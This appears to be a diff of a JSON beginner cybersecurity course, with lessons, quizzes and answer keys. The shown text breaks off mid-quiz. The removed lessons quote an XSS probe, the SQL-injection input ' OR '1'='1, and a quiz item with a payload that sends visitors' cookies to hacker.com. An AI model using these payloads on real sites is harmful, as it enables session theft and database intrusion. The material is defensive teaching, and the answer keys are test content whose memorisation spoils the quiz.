@@ -1,384 +1,365 @@
 [
-    {
-        "id": "cybersecurity_beginner",
-        "title": "Cybersecurity Beginner",
-        "path": "Cybersecurity",
-        "level": "Beginner",
-        "description": "Master the fundamental principles of digital defense. This course takes you from zero knowledge to understanding the CIA Triad, application security, network privacy, and incident response through the lens of real-world attacks.",
-        "imagePath": "assets/icons/cyber_beginner.png",
-        "modules": [
-            {
-                "id": "m_1",
-                "title": "Core Security Fundamentals",
-                "lessons": [
-                    {
-                        "id": "lesson_1",
-                        "title": "How Cybersecurity Protects Us",
-                        "summary": "In 2017, the WannaCry ransomware attack locked computers in hospitals worldwide, forcing ambulances to be redirected and surgeries to be canceled. When you understand cybersecurity, you aren't just protecting files on a hard drive; you are protecting human lives, businesses, and privacy from catastrophic disruption. It is the digital armor that keeps modern society functioning.\n\nCybersecurity is the practice of defending computers, servers, mobile devices, electronic systems, networks, and data from malicious attacks. Think of your digital life as a medieval castle. The router is the drawbridge, passwords are the guards, and encryption is the secret code used by the king's messengers. If a guard falls asleep or the drawbridge is left down, the entire castle can be compromised. In the digital world, attackers are constantly probing your defenses to find a single point of failure. This field relies heavily on the CIA Triad: Confidentiality (only authorized people can see the data), Integrity (the data hasn't been tampered with or modified), and Availability (the data is there when you need it). By learning to think like both a defender and an attacker, you can anticipate threats before they become a reality. Modern security also emphasizes \"Zero Trust,\" which means never trusting anything inside or outside the network perimeter automatically—every request must be verified before granting access.\n\n> **Defender vs Attacker:**\n> **Defender:** \"I must secure every possible entry point to my network, patch all software, and train my users not to click bad links.\"\n> **Attacker:** \"I only need to find *one* weak password, *one* unpatched server, or trick *one* employee to compromise the entire system.\"\n\nOne of the first tools both attackers and defenders use is `ping`, which checks if a target computer is online and responding.\n// With comments:\nping 8.8.8.8 // 'ping' is the command, '8.8.8.8' is the IP address of the target (Google's DNS)\n\n// Clean version:\nping 8.8.8.8\n\nImagine you are setting up a secure network for a small business. Before securing it, you need to know what devices are visible. You can use Nmap (Network Mapper), an industry-standard tool, to discover active devices on a network segment.\nUsage: `nmap -sn 192.168.1.0/24`\nThis command tells Nmap to perform a \"ping sweep\" across all 256 possible IP addresses in your home network to see who is connected. Defenders use this to find unauthorized devices (like a rogue laptop), while attackers use it to find targets.\n\n1. **Relying Only on Antivirus**\n// WRONG: Thinking you are completely safe just because Windows Defender is running.\n// CORRECT: Using antivirus alongside strong passwords, multi-factor authentication, and regular updates.\nAntivirus looks for known threats, but it cannot stop a zero-day attack (a brand-new vulnerability) or prevent you from voluntarily handing over your password in a phishing email.\n\n2. **Password Reuse**\n// WRONG: Using the password \"Summer2024!\" for your email, bank, and gaming accounts.\n// CORRECT: Using a unique, randomly generated password for every account, managed by a Password Manager.\nIf a gaming forum is hacked and your password is leaked, attackers will try that same password on your bank account.\n\n3. **Ignoring Updates**\n// WRONG: Clicking \"Remind me later\" on system updates for months.\n// CORRECT: Enabling automatic updates for your OS and critical applications.\nUpdates usually contain patches for critical security holes that hackers actively exploit.\n\nChallenge: Use the ping command to check if the Cloudflare DNS server (1.1.1.1) is online.\nHint: Open your terminal and type the command followed by the target IP.\nExpected output: Reply from 1.1.1.1: bytes=32 time=14ms TTL=58\n\nSolution: \n```bash\nping 1.1.1.1\n```\n\n- Master the CIA Triad (Confidentiality, Integrity, Availability) as the foundation of all security decisions.\n- Assume breach: always act as if attackers are already trying to get in, and layer your defenses accordingly.\n- Keep all software updated, as patches are the primary defense against newly discovered vulnerabilities.\n\nIn the next lesson, Application Security Basics, we will explore how attackers exploit software vulnerabilities and how you can lock down the applications you use every day.\n\nOnly use this on systems you own or have written permission to test.",
-                        "resources": [],
-                        "quiz": [
-                            {
-                                "question": "Which pillar of the CIA Triad is violated if an attacker successfully deletes a critical database, making it inaccessible to the company?",
-                                "options": [
-                                    "Confidentiality",
-                                    "Availability",
-                                    "Integrity",
-                                    "Authentication"
-                                ],
-                                "answer": "Availability"
-                            },
-                            {
-                                "question": "Why is 'Assume Breach' considered a superior mindset to 'Perimeter Defense' in modern cybersecurity?",
-                                "options": [
-                                    "Because it is cheaper to implement than a firewall.",
-                                    "Because firewalls are no longer effective against any type of attack.",
-                                    "Because it acknowledges that attackers will eventually find a way in, requiring internal layers of defense.",
-                                    "Because it allows employees to share passwords safely."
-                                ],
-                                "answer": "Because it acknowledges that attackers will eventually find a way in, requiring internal layers of defense."
-                            },
-                            {
-                                "question": "Given this command: `nmap -sn 10.0.0.0/24`. If the output shows an unknown device at 10.0.0.15, what is the most professional first step for a defender?",
-                                "options": [
-                                    "Immediately launch a counter-attack against that IP address.",
-                                    "Ignore it, as it is likely a guest's smartphone.",
-                                    "Identify the device's MAC address and verify it against the company's authorized equipment list.",
-                                    "Shut down the entire network to prevent data theft."
-                                ],
-                                "answer": "Identify the device's MAC address and verify it against the company's authorized equipment list."
-                            }
-                        ]
-                    },
-                    {
-                        "id": "lesson_2",
-                        "title": "Application Security Basics",
-                        "summary": "The devastating Log4Shell vulnerability in 2021 proved that a single flaw in a tiny, obscure piece of application code could expose servers at Amazon, Apple, and Tesla to complete takeover. Understanding application security is the only way to stop attackers from turning your everyday software into a weapon.\n\nApplication security involves finding and fixing vulnerabilities in software before attackers can exploit them. Think of an application as a bank branch. You can have a secure perimeter (firewalls/network security), but if the vault door inside the bank has a broken lock (an application vulnerability), the money is still at risk. Applications often take input from users—like a login form, a search bar, or a file upload. If the application blindly trusts that input without checking it (input validation), an attacker can send malicious commands directly to the underlying database (SQL Injection) or the user's browser (Cross-Site Scripting). This lesson focuses on the principle of \"Defense in Depth\" within the app itself, ensuring that even if an attacker bypasses the network firewall, the application code remains a resilient barrier. We will also explore \"Least Privilege,\" ensuring an app only has the exact permissions it needs and nothing more.\n\n> **Defender vs Attacker:**\n> **Defender:** \"I must validate every single piece of data the user submits to ensure it doesn't contain malicious code.\"\n> **Attacker:** \"I'll try typing database commands or scripts into the username field to see if the application accidentally executes them.\"\n\nWhen testing application inputs, attackers often look for Cross-Site Scripting (XSS).\n// With comments:\n<script>alert(\"Hacked!\")</script> // <script> opens JavaScript, alert pops up a box, </script> closes it.\n\n// Clean version:\n<script>alert(\"Hacked!\")</script>\n\nA login validator checking password strength. If an application requires a password, it shouldn't just check the length. It needs robust validation to prevent \"Brute Force\" (guessing) attacks.\nImagine a Python backend checking a password:\n```python\nimport re\nif len(password) >= 12 and re.search(r\"\\d\", password) and re.search(r\"[A-Z]\", password):\n    print(\"Password meets complexity requirements.\")\n```\nThis code validates that the password is at least 12 characters, contains a number, and contains an uppercase letter, defending against basic automated dictionary attacks.\n\n1. **Trusting User Input**\n// WRONG: Inserting user input directly into a database query.\n// CORRECT: Using \"parameterized queries\" to strip out malicious code.\nIf you trust user input, attackers can perform SQL Injection, deleting or stealing your entire database.\n\n2. **Granting Excessive Permissions**\n// WRONG: Running a web application server as the root/administrator user.\n// CORRECT: Running the application as a restricted user with access only to necessary files.\nIf an attacker compromises an app running as root, they instantly gain total control of the entire server.\n\n3. **Hardcoding Secrets**\n// WRONG: Typing API keys or database passwords directly into the application's source code.\n// CORRECT: Using environment variables or a secure secret manager.\nHardcoded secrets often end up accidentally published to public repositories like GitHub where attackers scrape them instantly.\n\nChallenge: Write a secure password prompt concept. If you type `<script>bad()</script>`, how should a secure application handle it?\nHint: Should the application run it, or convert it to plain text (encoding)?\nExpected output: The application converts `<` to `&lt;` to neutralize the code.\n\nSolution: \n```javascript\nconst safeInput = rawInput.replace(/</g, \"&lt;\").replace(/>/g, \"&gt;\");\n```\n\n- Never trust user input; always validate, sanitize, and encode data before processing it.\n- Apply the principle of least privilege to ensure apps only have the minimum access necessary.\n- Avoid hardcoding sensitive credentials in source code to prevent accidental leaks.\n\nIn the next lesson, Protecting Your Privacy Online, we will move from defending applications to defending your personal data as it travels across the public internet.\n\nOnly use this on systems you own or have written permission to test.",
-                        "resources": [],
-                        "quiz": [
-                            {
-                                "question": "Which vulnerability occurs when an application takes user input and uses it to build a database query without proper sanitization?",
-                                "options": [
-                                    "Cross-Site Scripting (XSS)",
-                                    "SQL Injection (SQLi)",
-                                    "Denial of Service (DoS)",
-                                    "Broken Access Control"
-                                ],
-                                "answer": "SQL Injection (SQLi)"
-                            },
-                            {
-                                "question": "Why is running a web server as the 'root' or 'Administrator' user considered a critical security failure?",
-                                "options": [
-                                    "Because it makes the website load slower for users.",
-                                    "Because it allows the web server to use more RAM than necessary.",
-                                    "Because any vulnerability in the web server could give an attacker full system-level access.",
-                                    "Because root users cannot access encrypted databases."
-                                ],
-                                "answer": "Because any vulnerability in the web server could give an attacker full system-level access."
-                            },
-                            {
-                                "question": "Given this code: `user_comment = \"<script>document.location='http://hacker.com/steal?cookie='+document.cookie</script>\"`. If this is displayed on a page to other users, what is the most likely intended attack?",
-                                "options": [
-                                    "Stealing the database password from the server.",
-                                    "Performing a Man-in-the-Middle attack on the router.",
-                                    "Stealing the session cookies of other users viewing the comment.",
-                                    "Crashing the user's computer by overloading the CPU."
-                                ],
-                                "answer": "Stealing the session cookies of other users viewing the comment."
-                            }
-                        ]
-                    },
-                    {
-                        "id": "lesson_3",
-                        "title": "Protecting Your Privacy Online",
-                        "summary": "When Edward Snowden leaked NSA documents in 2013, the world learned that governments and corporations were intercepting massive amounts of unencrypted internet traffic. Protecting your privacy online isn't about having something to hide; it's about taking control of your personal data before it is harvested or stolen.\n\nEvery time your device connects to the internet, it sends packets of data across a vast network of routers owned by coffee shops, ISPs, and tech giants. Think of an unencrypted internet connection like sending a postcard through the mail: anyone who handles the postcard can read the message written on the back. Online privacy relies heavily on encryption, which turns that postcard into a locked safe. A Virtual Private Network (VPN) creates an encrypted tunnel between your device and a secure server, masking your IP address and scrambling your traffic. Even if a hacker on a public Wi-Fi network intercepts your data using a technique called a \"Man-in-the-Middle\" (MitM) attack, they will only see unreadable gibberish. Furthermore, ensuring that you use HTTPS (Hypertext Transfer Protocol Secure) ensures that the communication between your browser and the website is encrypted using TLS (Transport Layer Security).\n\n> **Defender vs Attacker:**\n> **Defender:** \"I must assume all public networks are compromised and use a VPN and HTTPS to encrypt my traffic in transit.\"\n> **Attacker:** \"I'll sit on this coffee shop Wi-Fi and use a packet sniffer to capture unencrypted passwords and session cookies from unsuspecting users.\"\n\nYou can verify if a website is encrypting your connection using the command line tool `curl`.\n// With comments:\ncurl -I https://google.com // '-I' fetches only the HTTP headers, checking for a secure HTTPS response.\n\n// Clean version:\ncurl -I https://google.com\n\nA network scanner capturing traffic. Attackers use tools like Wireshark or `tcpdump` to eavesdrop on networks. \n`tcpdump -i eth0 port 80`\nThis command tells the system to listen on the 'eth0' network interface and capture all traffic on port 80 (unencrypted HTTP). If you log into a website over HTTP, an attacker running this command will see your username and password in plain text. This is why forcing HTTPS (port 443) and using a VPN is mandatory for privacy.\n\n1. **Trusting Public Wi-Fi**\n// WRONG: Logging into your bank account on an open airport Wi-Fi network without a VPN.\n// CORRECT: Enabling a reputable VPN before connecting to any untrusted network.\nOpen Wi-Fi networks can easily be spoofed by an attacker sitting nearby with a laptop using an \"Evil Twin\" attack.\n\n2. **Ignoring HTTPS Warnings**\n// WRONG: Clicking \"Proceed anyway\" when your browser warns you that a connection is not private.\n// CORRECT: Closing the tab immediately, as the warning indicates the certificate is invalid or being intercepted.\nBypassing this warning means you are likely falling victim to a MitM attack where the hacker is providing a fake certificate.\n\n3. **Oversharing on Social Media**\n// WRONG: Posting a picture of your boarding pass or new office ID badge online.\n// CORRECT: Never posting barcodes, QR codes, or high-res images of personal documents.\nAttackers use OSINT (Open Source Intelligence) to extract data from your photos to reset your passwords or physically bypass security.\n\nChallenge: You want to check if a website supports secure connections. What URL prefix should you look for, and what port does it run on?\nHint: It's the secure version of HTTP.\nExpected output: HTTPS on port 443.\n\nSolution: \nHTTPS (Hypertext Transfer Protocol Secure) on Port 443.\n\n- Always use a VPN on public or untrusted networks to encrypt your traffic and hide your IP address.\n- Never bypass browser security warnings regarding invalid SSL/TLS certificates.\n- Minimize your digital footprint; attackers use publicly available information to craft targeted phishing attacks.\n\nIn the final lesson, Final Assessment, we will test your ability to apply these concepts—from securing networks to validating applications—in real-world scenarios.\n\nOnly use this on systems you own or have written permission to test.",
-                        "resources": [],
-                        "quiz": [
-                            {
-                                "question": "Which protocol is used to ensure that data sent between a web browser and a website is encrypted?",
-                                "options": [
-                                    "HTTP",
-                                    "FTP",
-                                    "HTTPS",
-                                    "DNS"
-                                ],
-                                "answer": "HTTPS"
-                            },
-                            {
-                                "question": "If you are connected to a VPN, what part of your network identity is hidden from the websites you visit?",
-                                "options": [
-                                    "Your physical MAC address.",
-                                    "Your operating system version.",
-                                    "Your true public IP address.",
-                                    "Your computer's internal username."
-                                ],
-                                "answer": "Your true public IP address."
-                            },
-                            {
-                                "question": "Given this command: `tcpdump -i eth0 port 80`. If you see a line containing `POST /login HTTP/1.1` followed by `username=admin&password=Password123`, what does this prove?",
-                                "options": [
-                                    "The connection is securely encrypted using TLS.",
-                                    "The website is using unencrypted HTTP, allowing the password to be captured in plain text.",
-                                    "The user has a strong password that is impossible to hack.",
-                                    "The VPN is working correctly to hide the user's data."
-                                ],
-                                "answer": "The website is using unencrypted HTTP, allowing the password to be captured in plain text."
-                            }
-                        ]
-                    },
-                    {
-                        "id": "lesson_4",
-                        "title": "Final Assessment",
-                        "summary": "The catastrophic SolarWinds supply chain attack of 2020 demonstrated that even the most advanced cybersecurity firms and government agencies can be breached. Security is not a product you buy; it is a continuous mindset that assumes every layer can fail.\n\nIn the real world, cybersecurity incidents rarely happen because of a complex, movie-style hacking sequence. They happen because an employee reused a password, an administrator forgot to patch a server, or a developer trusted user input. Comprehensive security requires \"Defense in Depth\"—layering multiple security controls (firewalls, Multi-Factor Authentication, encryption, endpoint detection) so that if one fails, the others catch the breach. This lesson tests your ability to synthesize everything you've learned. You must evaluate risks, understand the tools used by adversaries (like Nmap and Wireshark), and enforce the principles of least privilege and zero trust across your environment. Remember that \"Security by Obscurity\"—trying to hide a secret instead of securing it—is a failed strategy that will only delay a determined attacker.\n\n> **Defender vs Attacker:**\n> **Defender:** \"I have deployed firewalls, antivirus, and MFA. My defense in depth strategy is solid.\"\n> **Attacker:** \"I'll bypass all of that by sending a convincing phishing email to the CEO and stealing their authenticated session token.\"\n\nA powerful tool for investigating potential security incidents is `netstat`, which shows active network connections.\n// With comments:\nnetstat -ano // '-a' shows all connections, '-n' shows numerical addresses, '-o' shows the owning process ID.\n\n// Clean version:\nnetstat -ano\n\nAn incident responder checking for malware. If you suspect a machine is compromised, you need to see what it is connecting to. Running `netstat -ano` on Windows might reveal an established connection to a known malicious IP address on port 4444 (a common Metasploit payload port). By looking at the Process ID (PID) associated with that connection, the defender can track down exactly which malicious executable is running on the system and terminate it immediately.\n\n1. **Security by Obscurity**\n// WRONG: Changing the SSH port from 22 to 2222 and thinking hackers won't find it.\n// CORRECT: Using strong cryptographic keys and a firewall to restrict access, regardless of the port.\nAttackers use automated port scanners like Nmap that will find the open port in seconds.\n\n2. **Neglecting Insider Threats**\n// WRONG: Assuming all employees are trustworthy and giving them unrestricted network access.\n// CORRECT: Implementing Zero Trust architecture, where every user must verify their identity constantly.\nInsider threats, whether malicious or negligent, are responsible for a significant percentage of data breaches.\n\n3. **Lack of Incident Response Planning**\n// WRONG: Assuming you will never be hacked and having no plan for when it happens.\n// CORRECT: Creating and regularly testing an Incident Response (IR) plan.\nWhen ransomware hits, panic causes mistakes; a well-rehearsed plan saves the company.\n\nChallenge: Using standard command line tools, how would you check which active network connections your machine currently has?\nHint: It's a network statistics command.\nExpected output: A list of Local Addresses, Foreign Addresses, and States (like ESTABLISHED).\n\nSolution: \n`netstat -ano` (Windows) or `netstat -tunlp` (Linux)\n\n- Defense in depth means layering your security controls so a single failure doesn't compromise the entire system.\n- Security by obscurity is not actual security; rely on strong encryption and access controls.\n- Always have an incident response plan ready before an attack happens.\n\nCongratulations on completing the first module! You will now proceed to the course final quiz to prove your mastery.\n\nOnly use this on systems you own or have written permission to test.",
-                        "resources": [],
-                        "quiz": [
-                            {
-                                "question": "What is the primary objective of a 'Defense in Depth' strategy?",
-                                "options": [
-                                    "To make the network as fast as possible for users.",
-                                    "To ensure that if one security control fails, other layers are in place to prevent a total breach.",
-                                    "To use the most expensive security software on the market.",
-                                    "To hide the company's servers in a secret location."
-                                ],
-                                "answer": "To ensure that if one security control fails, other layers are in place to prevent a total breach."
-                            },
-                            {
-                                "question": "Why is 'Security by Obscurity' (e.g., hiding a login page at a random URL) considered ineffective against professional attackers?",
-                                "options": [
-                                    "Because it is illegal in most countries.",
-                                    "Because automated tools like Nmap and web crawlers can easily discover hidden resources.",
-                                    "Because it uses too much electricity on the server.",
-                                    "Because search engines will flag the site as malicious."
-                                ],
-                                "answer": "Because automated tools like Nmap and web crawlers can easily discover hidden resources."
-                            },
-                            {
-                                "question": "Given this scenario: A user finds a USB drive in the parking lot and plugs it into their workstation. Minutes later, the system shows an unauthorized connection to a remote IP on port 4444. What command would help you find the malicious software's Process ID?",
-                                "options": [
-                                    "ping 127.0.0.1",
-                                    "netstat -ano",
-                                    "ipconfig /all",
-                                    "curl -I google.com"
-                                ],
-                                "answer": "netstat -ano"
-                            }
-                        ]
-                    }
-                ]
-            },
-            {
-                "id": "cybersecurity_beginner_final_module",
-                "title": "Course Final Quiz",
-                "lessons": [
-                    {
-                        "id": "cybersecurity_beginner_final_lesson",
-                        "title": "Cybersecurity Beginner Final Quiz (20 Questions)",
-                        "summary": "The 2013 Target data breach, where hackers stole 40 million credit card numbers, didn't happen through a direct attack on Target's main servers, but through a compromised HVAC vendor. This final quiz tests your ability to see the broader threat landscape and the critical role of continuous monitoring.\n\nIn professional cybersecurity, knowledge must translate into rapid, decisive action. As you transition from beginner concepts to practical application, you must consolidate your understanding of network discovery (Nmap), application validation, and encrypted communications (VPN/HTTPS). A holistic security posture requires vigilance at the endpoint (your PC), the perimeter (the network), and the data layer (the application). The attacker only needs to find one crack in this armor, such as an unreviewed log file or a forgotten software patch. This final lesson focuses on the importance of log analysis using tools like `tail` to monitor system health and detect unauthorized access in real-time. By reviewing these core principles, you solidify the foundation required to operate in a professional Security Operations Center (SOC).\n\n> **Defender vs Attacker:**\n> **Defender:** \"I must continuously audit every vendor, employee, and system that connects to my network using real-time log monitoring.\"\n> **Attacker:** \"I'll bypass the heavily guarded front door by attacking the weakly secured third-party vendor who has a key to the building.\"\n\nReviewing system logs is the cornerstone of defensive security.\n// With comments:\ntail -f /var/log/auth.log // 'tail -f' outputs the last lines of a file and follows it in real-time, checking the authentication log for login attempts.\n\n// Clean version:\ntail -f /var/log/auth.log\n\nA Blue Team analyst monitoring for brute-force attacks on a Linux server. If an attacker is trying to guess passwords, the auth log will show hundreds of failed attempts. \n`tail -f /var/log/auth.log | grep \"Failed password\"` \nThis command streams the log file live and filters it to only show lines containing \"Failed password\". If the defender sees a rapid stream of these messages from a single IP address, they can use an automated script or a firewall rule to block that IP in seconds, stopping the attack before the hacker guesses the correct password.\n\n1. **Ignoring Logs**\n// WRONG: Collecting gigabytes of security logs but never actually reviewing them or setting up alerts.\n// CORRECT: Forwarding logs to a SIEM (Security Information and Event Management) system to trigger alerts.\nLogs are useless if nobody is looking at them when an attack occurs.\n\n2. **Alert Fatigue**\n// WRONG: Configuring security tools to alert on every single minor event.\n// CORRECT: Tuning security systems to only alert on high-fidelity, actionable threats.\nIf everything is an emergency, nothing is an emergency; analysts will eventually ignore the real attack.\n\n3. **Failing to Isolate Compromised Systems**\n// WRONG: Leaving a malware-infected machine connected to the network while you try to fix it.\n// CORRECT: Immediately disconnecting the infected machine from the network (pulling the cable).\nRansomware spreads laterally in seconds; isolation is the most critical first step in incident response.\n\nChallenge: Write a Linux command to view the last 20 lines of the system log file `/var/log/syslog`.\nHint: The command relates to the \"tail\" of a file, with a flag for the number of lines.\nExpected output: The last 20 lines of the log file printed to the terminal.\n\nSolution: \n`tail -n 20 /var/log/syslog`\n\n- Continuous monitoring and log analysis are required to detect breaches before data is stolen.\n- Rapid isolation of compromised systems is the most effective way to stop the spread of a network attack.\n- Supply chain attacks prove that your security is only as strong as your weakest trusted vendor.\n\nCongratulations on completing the first module! You will now proceed to the Advanced course where you will learn to utilize professional exploit tools like Metasploit and Burp Suite.\n\nOnly use this on systems you own or have written permission to test.",
-                        "resources": [],
-                        "quiz": [
-                            {
-                                "question": "What is the primary function of a SIEM (Security Information and Event Management) system in a professional security environment?",
-                                "options": [
-                                    "To automatically delete old files to save disk space.",
-                                    "To collect, aggregate, and analyze security logs from across the entire network to detect suspicious activity.",
-                                    "To provide a faster internet connection for the IT department.",
-                                    "To physically lock the doors of the server room."
-                                ],
-                                "answer": "To collect, aggregate, and analyze security logs from across the entire network to detect suspicious activity."
-                            },
-                            {
-                                "question": "In the context of the Target data breach, how did the attackers gain initial access to the company's network?",
-                                "options": [
-                                    "By guessing the CEO's password.",
-                                    "By physically breaking into the Target headquarters.",
-                                    "By compromising a third-party HVAC vendor that had network access.",
-                                    "By exploiting a zero-day vulnerability in the bank's main website."
-                                ],
-                                "answer": "By compromising a third-party HVAC vendor that had network access."
-                            },
-                            {
-                                "question": "Given this command: `tail -f /var/log/auth.log | grep \"Failed password\"`. If an analyst sees 500 lines appear in 10 seconds from the same IP address, what is the most likely attack occurring?",
-                                "options": [
-                                    "A user has forgotten their password and is trying to remember it.",
-                                    "A Distributed Denial of Service (DDoS) attack is targeting the website.",
-                                    "A Brute-Force attack where an automated script is trying to guess login credentials.",
-                                    "A hardware failure in the server's hard drive."
-                                ],
-                                "answer": "A Brute-Force attack where an automated script is trying to guess login credentials."
-                            },
-                            {
-                                "question": "An attacker calls an employee pretending to be from the IT department and asks for their password to 'fix a network issue'. What is this technique called?",
-                                "options": [
-                                    "Phishing",
-                                    "Pretexting",
-                                    "SQL Injection",
-                                    "Smishing"
-                                ],
-                                "answer": "Pretexting"
-                            },
-                            {
-                                "question": "A user downloads a free 'game' from an untrusted site. When run, it steals browser cookies while the game plays normally. What type of malware is this?",
-                                "options": [
-                                    "Worm",
-                                    "Virus",
-                                    "Trojan",
-                                    "Rootkit"
-                                ],
-                                "answer": "Trojan"
-                            },
-                            {
-                                "question": "A bank wants to ensure that a customer's account balance cannot be changed by anyone except an authorized transaction. Which CIA pillar is being protected?",
-                                "options": [
-                                    "Confidentiality",
-                                    "Integrity",
-                                    "Availability",
-                                    "Non-repudiation"
-                                ],
-                                "answer": "Integrity"
-                            },
-                            {
-                                "question": "Which of the following is an example of 'something you have' in the context of Multi-Factor Authentication (MFA)?",
-                                "options": [
-                                    "A password",
-                                    "A fingerprint scan",
-                                    "A physical security token",
-                                    "A PIN code"
-                                ],
-                                "answer": "A physical security token"
-                            },
-                            {
-                                "question": "What is the primary role of a firewall in a network?",
-                                "options": [
-                                    "To encrypt all outgoing emails.",
-                                    "To monitor and control incoming and outgoing traffic based on security rules.",
-                                    "To store backups of all server data.",
-                                    "To scan files for viruses before they are opened."
-                                ],
-                                "answer": "To monitor and control incoming and outgoing traffic based on security rules."
-                            },
-                            {
-                                "question": "Given the input `' OR '1'='1` in a login field, what is the attacker likely trying to perform?",
-                                "options": [
-                                    "Cross-Site Scripting (XSS)",
-                                    "Brute-Force attack",
-                                    "SQL Injection (SQLi)",
-                                    "Man-in-the-Middle (MitM)"
-                                ],
-                                "answer": "SQL Injection (SQLi)"
-                            },
-                            {
-                                "question": "What is the core philosophy of 'Zero Trust' architecture?",
-                                "options": [
-                                    "Trust no one outside the network but trust everyone inside.",
-                                    "Trust everyone by default and verify only if suspicious.",
-                                    "Never trust, always verify every request regardless of origin.",
-                                    "Disable all passwords and use only fingerprints."
-                                ],
-                                "answer": "Never trust, always verify every request regardless of origin."
-                            },
-                            {
-                                "question": "If your screen suddenly shows a timer and demands payment in Bitcoin to unlock your files, you are likely a victim of:",
-                                "options": [
-                                    "Adware",
-                                    "Ransomware",
-                                    "Spyware",
-                                    "Logic Bomb"
-                                ],
-                                "answer": "Ransomware"
-                            },
-                            {
-                                "question": "Which tool would a security professional use to discover which ports (like 80, 443, 22) are open on a remote server?",
-                                "options": [
-                                    "Wireshark",
-                                    "Metasploit",
-                                    "Nmap",
-                                    "Burp Suite"
-                                ],
-                                "answer": "Nmap"
-                            },
-                            {
-                                "question": "What is the primary benefit of using a 'Salt' in password hashing?",
-                                "options": [
-                                    "It makes the password longer and harder to type.",
-                                    "It prevents attackers from using pre-computed Rainbow Tables to crack hashes.",
-                                    "It encrypts the password twice for double security.",
-                                    "It allows the user to recover their password more easily."
-                                ],
-                                "answer": "It prevents attackers from using pre-computed Rainbow Tables to crack hashes."
-                            },
-                            {
-                                "question": "A 'Zero-Day' vulnerability refers to a security flaw that:",
-                                "options": [
-                                    "Has been patched for zero days.",
-                                    "Is known to the vendor but has not yet been exploited.",
-                                    "Has been discovered by attackers but has no available patch from the vendor.",
-                                    "Occurs only at midnight on the first day of the month."
-                                ],
-                                "answer": "Has been discovered by attackers but has no available patch from the vendor."
-                            },
-                            {
-                                "question": "You receive a text message claiming your Amazon account is locked with a link to 'verify your identity'. This is an example of:",
-                                "options": [
-                                    "Phishing",
-                                    "Smishing",
-                                    "Vishing",
-                                    "Whaling"
-                                ],
-                                "answer": "Smishing"
-                            },
-                            {
-                                "question": "An attacker gathers information about a target company by searching public social media profiles and LinkedIn. This is known as:",
-                                "options": [
-                                    "Active Scanning",
-                                    "OSINT (Open Source Intelligence)",
-                                    "Social Engineering",
-                                    "Packet Sniffing"
-                                ],
-                                "answer": "OSINT (Open Source Intelligence)"
-                            },
-                            {
-                                "question": "Why should a marketing intern not have administrator access to the company's core database server?",
-                                "options": [
-                                    "To save the server from excessive network traffic.",
-                                    "To follow the Principle of Least Privilege and minimize the impact if their account is compromised.",
-                                    "To prevent them from accidentally deleting their own marketing files.",
-                                    "Because interns are usually not trained in SQL syntax."
-                                ],
-                                "answer": "To follow the Principle of Least Privilege and minimize the impact if their account is compromised."
-                            },
-                            {
-                                "question": "Which tool is used to capture and analyze individual data packets as they travel across a network?",
-                                "options": [
-                                    "Nmap",
-                                    "Wireshark",
-                                    "Netstat",
-                                    "Ping"
-                                ],
-                                "answer": "Wireshark"
-                            },
-                            {
-                                "question": "During an active malware outbreak, why is 'Isolation' the first priority in the Incident Response cycle?",
-                                "options": [
-                                    "To identify the attacker's home address immediately.",
-                                    "To prevent the malware from spreading to other systems on the network (lateral movement).",
-                                    "To make it easier to delete the infected files manually.",
-                                    "To avoid paying the ransom demand."
-                                ],
-                                "answer": "To prevent the malware from spreading to other systems on the network (lateral movement)."
-                            },
-                            {
-                                "question": "What does the 'S' in HTTPS signify, and what protocol does it primarily rely on today for encryption?",
-                                "options": [
-                                    "Speed (using UDP)",
-                                    "Secure (using TLS)",
-                                    "System (using SSH)",
-                                    "Standard (using TCP)"
-                                ],
-                                "answer": "Secure (using TLS)"
-                            }
-                        ]
-                    }
-                ]
-            }
+  {
+    "id": "cybersecurity_beginner",
+    "title": "Cybersecurity Beginner",
+    "path": "Cybersecurity",
+    "level": "Beginner",
+    "description": "Start with everyday security decisions, then practice protecting an account and responding to a suspicious sign-in.",
+    "modules": [
+      {
+        "id": "cybersecurity_beginner_m1",
+        "title": "Security fundamentals",
+        "lessons": [
+          {
+            "id": "cybersecurity_beginner_the_three_goals_of_security",
+            "title": "The three goals of security",
+            "summary": "Confidentiality controls who can see information. Integrity protects it from unauthorized changes. Availability keeps it accessible when needed. A clinic might restrict access to patient files, record changes, and maintain a tested recovery copy.\n\nRemember\nKeep it private, accurate, and available.\n\nTry it\nFor a shared class calendar, name one failure that affects each of the three goals.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Which goal fails when someone silently changes a grade?",
+                "options": [
+                  "Integrity",
+                  "Availability",
+                  "Confidentiality",
+                  "Convenience"
+                ],
+                "answer": "Integrity"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_assets_threats_and_risk",
+            "title": "Assets, threats, and risk",
+            "summary": "An asset is something you value, such as a device or your photos. A threat is something that could harm it. A weakness makes harm easier. Risk combines the chance of harm with its impact. An unprotected laptop in a busy public space has a different risk from a locked desktop at home.\n\nRemember\nName what matters, what could go wrong, and how much it would hurt.\n\nTry it\nIdentify one asset, one threat, and one practical protection for a phone you use.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "What makes losing a phone with irreplaceable photos more serious?",
+                "options": [
+                  "The file names are longer",
+                  "The impact is higher",
+                  "The Wi-Fi is slower",
+                  "The screen is brighter"
+                ],
+                "answer": "The impact is higher"
+              }
+            ]
+          },
+          {
+            "id": "cybersecurity_beginner_protect_only_what_you_need",
+            "title": "Protect only what you need",
+            "summary": "Extra copies and extra access create more places where sensitive information can end up. Keep the information you actually need, label it by sensitivity, and remove access when it is no longer needed. Before sharing a link, check the audience and whether recipients need to edit.\n\nRemember\nKeep less, share narrowly, review access.\n\nTry it\nDraft sharing settings for a team schedule and a private payroll spreadsheet.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "A teammate needs to read a private document. What is the smallest useful access?",
+                "options": [
+                  "Edit access for everyone",
+                  "A public link",
+                  "View access for that teammate",
+                  "Ownership of the whole folder"
+                ],
+                "answer": "View access for that teammate"
+              }
+            ]
+          }
         ]
-    }
+      },
+      {
+        "id": "cybersecurity_beginner_m2",
+        "title": "Accounts and identity",
+        "lessons": [
+          {
+            "id": "cybersecurity_beginner_strong_passwords_and_managers",
+            "title": "Strong passwords and managers",
+            "summary": "A long, unique password limits the damage from a leak at another service. A password manager can generate and remember unique passwords. Protect the manager with a strong master passphrase and a second factor, and plan how you would recover it.\n\nRemember\nOne account, one password.\n\nTry it\nGenerate a sample password in a manager without saving or sharing it. Explain why reuse is risky.",
+            "resources": [],
+            "quiz": [
+              {
